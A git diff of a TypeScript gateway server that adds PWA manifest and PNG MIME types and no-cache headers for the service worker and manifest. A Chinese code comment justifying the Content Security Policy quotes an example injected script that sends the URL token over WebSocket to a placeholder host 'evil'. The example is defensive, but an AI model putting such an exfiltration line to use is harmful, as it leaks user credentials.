@@ -9,7 +9,7 @@ import { createReadStream, existsSync, mkdirSync, readFileSync, readdirSync, rea
 import { type ChildProcess, spawn } from "node:child_process";
 import { type IncomingMessage, type ServerResponse, createServer } from "node:http";
 import type { Duplex } from "node:stream";
-import { extname, join, normalize, resolve, sep } from "node:path";
+import { basename, extname, join, normalize, resolve, sep } from "node:path";
 import { type WebSocket, WebSocketServer } from "ws";
 import { AuditLog } from "../audit/log.ts";
 import { assertScopedTokenKey } from "../modelgw/scoped-token.ts";
@@ -151,6 +151,9 @@ const MIME: Record<string, string> = {
 	".js": "text/javascript; charset=utf-8",
 	".css": "text/css; charset=utf-8",
 	".svg": "image/svg+xml",
+	// W10：PWA —— manifest 与图标
+	".webmanifest": "application/manifest+json",
+	".png": "image/png",
 };
 
 /** sessionId 会直接参与工作区路径拼接，必须限死字符集 */
@@ -2406,6 +2409,9 @@ export class Gateway {
 		}
 		res.writeHead(200, {
 			"content-type": MIME[extname(file)] ?? "application/octet-stream",
+			// W10：sw.js 与 manifest 加 no-cache（HTTP 缓存不得钉住旧版本，否则 SW 更新与
+			// manifest 变更可能长期不可达）；其余静态头不变
+			...(basename(file) === "sw.js" || extname(file) === ".webmanifest" ? { "cache-control": "no-cache" } : {}),
 			// demo 的 token 在 URL 里（已声明取舍），正因如此更需要 CSP 兜住 XSS。
 			// connect-src **不能**写 `ws: wss:` —— 那是 scheme-source，匹配任意主机，
 			// 注入的脚本一句 new WebSocket("wss://evil/?t="+location.search) 就把
